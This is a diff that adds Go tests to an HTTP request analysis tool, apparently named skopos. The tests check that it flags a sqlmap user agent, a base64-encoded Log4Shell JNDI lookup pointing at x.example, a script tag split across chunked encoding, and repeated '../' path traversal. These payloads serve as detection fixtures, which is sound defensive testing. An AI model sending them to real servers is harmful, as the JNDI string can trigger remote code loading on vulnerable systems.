@@ -19,6 +19,7 @@ import (
 	"testing"
 	"time"
 
+	"github.com/Koebes26/skopos/internal/analysis"
 	"github.com/Koebes26/skopos/internal/auth"
 	"github.com/Koebes26/skopos/internal/group"
 	"github.com/Koebes26/skopos/internal/rawhttp"
@@ -833,6 +834,69 @@ func TestFailMessages(t *testing.T) {
 			out.Error.Code != tc.code || out.Error.Message != tc.msg {
 			t.Errorf("%v: %d %s", tc.err, w.Code, w.Body)
 		}
+	}
+}
+
+func TestDetailFindings(t *testing.T) {
+	e := newEnv(t)
+	g := e.createGroup("/a")
+	w, _ := e.st.StartGroup(t.Context(), g.ID)
+	secret := base64.StdEncoding.EncodeToString([]byte("run ${jndi:ldap://x.example/a}"))
+	head := "POST /a HTTP/1.1\r\nUser-Agent: sqlmap/1.8\r\nX-Data: " + secret + "\r\nTransfer-Encoding: chunked\r\n\r\n"
+	body := "5\r\n<scri\r\n3\r\npt>\r\n0\r\n\r\n"
+	ids, err := e.st.WriteBatch(t.Context(), store.Batch{Requests: []store.Request{
+		request(w, []byte(head), []byte(body)),
+		request(w, []byte("GET /a HTTP/1.1\r\nHost: h\r\n\r\n"), nil),
+	}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	d, raw := e.detail(ids[0])
+	var got []string
+	for _, f := range d.Findings {
+		got = append(got, f.Code+"@"+f.In)
+	}
+	if want := "scanner_user_agent@head base64@head log4shell@decoded xss@body_decoded"; strings.Join(got, " ") != want {
+		t.Fatalf("findings %v, want %s", got, want)
+	}
+	if f := d.Findings[0]; at(d.Head, f.Range) != "sqlmap" || f.Variant != "sqlmap" || f.Parent != nil || f.Decoded != nil {
+		t.Errorf("scanner %+v", f)
+	}
+	if f := d.Findings[1]; at(d.Head, f.Range) != secret || string(f.Decoded) != "run ${jndi:ldap://x.example/a}" || f.DecodedSize != 30 || f.Truncated {
+		t.Errorf("base64 %+v", f)
+	}
+	if f := d.Findings[2]; f.Parent == nil || *f.Parent != 1 || string(d.Findings[1].Decoded[f.Range[0]:f.Range[1]]) != "${jndi:ldap://x.example/a}" {
+		t.Errorf("child %+v", f)
+	}
+	// The chunked body is analyzed decoded, where the marker is whole.
+	if f := d.Findings[3]; *f.Range != (span{0, 7}) {
+		t.Errorf("body %+v", f)
+	}
+	if !strings.Contains(raw, `"parent":1`) || !strings.Contains(raw, `"decoded":"cnVuICR7am5kaTpsZGFwOi8veC5leGFtcGxlL2F9"`) {
+		t.Errorf("JSON %s", raw)
+	}
+	if _, raw := e.detail(ids[1]); !strings.Contains(raw, `"findings":[],"findings_dropped":0`) {
+		t.Errorf("no findings: %s", raw)
+	}
+	ids, err = e.st.WriteBatch(t.Context(), store.Batch{Requests: []store.Request{
+		request(w, []byte("POST /a HTTP/1.1\r\n\r\n"), []byte(strings.Repeat("../", analysis.MaxFindings+7))),
+	}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if d, _ := e.detail(ids[0]); len(d.Findings) != analysis.MaxFindings || d.FindingsDropped != 7 {
+		t.Errorf("%d findings, %d dropped", len(d.Findings), d.FindingsDropped)
+	}
+}
+
+func TestFindingWithoutPlace(t *testing.T) {
+	// A failed analysis has no place in the bytes: no range, no parent.
+	b, err := json.Marshal(findingOf(analysis.Finding{Code: analysis.CodeFailed, In: analysis.InNone, Parent: -1}), marshalOptions)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if want := `{"code":"analysis_failed","range":null,"parent":null,"decoded":null,"decoded_size":0,"truncated":false}`; string(b) != want {
+		t.Errorf("%s, want %s", b, want)
 	}
 }
 
